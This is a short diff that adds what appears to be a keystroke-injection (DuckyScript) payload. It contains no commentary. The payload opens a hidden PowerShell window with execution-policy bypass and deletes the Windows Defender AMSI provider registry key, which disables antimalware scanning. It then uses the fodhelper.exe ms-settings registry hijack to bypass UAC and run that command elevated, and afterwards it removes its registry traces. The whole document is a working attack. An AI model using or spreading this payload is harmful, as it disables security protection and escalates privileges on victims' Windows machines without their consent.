@@ -1,0 +1,9 @@
+STRING powershell -NoP -NonI -WindowStyle hidden -Exec Bypass
+STRING $P="cmd.exe /c powershell New-Item 'HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFF}' -Fo
+STRING rce; Remove-Item -Path 'HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}' -Recurse; cmd.e
+STRING xe";Start-Sleep 1;New-Item "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Force;;New-ItemProperty -Path "HKC
+STRING U:\Software\Classes\ms-settings\Shell\Open\command" -Name "DelegateExecute" -Value "" -Force;Set-ItemProperty -Path "H
+STRING KCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "(default)" -Value $P -Force;Start-Process "C:\Windows\Sys
+STRING tem32\fodhelper.exe" -WindowStyle Hidden;Start-Sleep 3
+STRING powershell -NoP -NonI -Exec Bypass
+STRING Remove-Item "HKCU:\Software\Classes\ms-settings\" -Recurse -Force
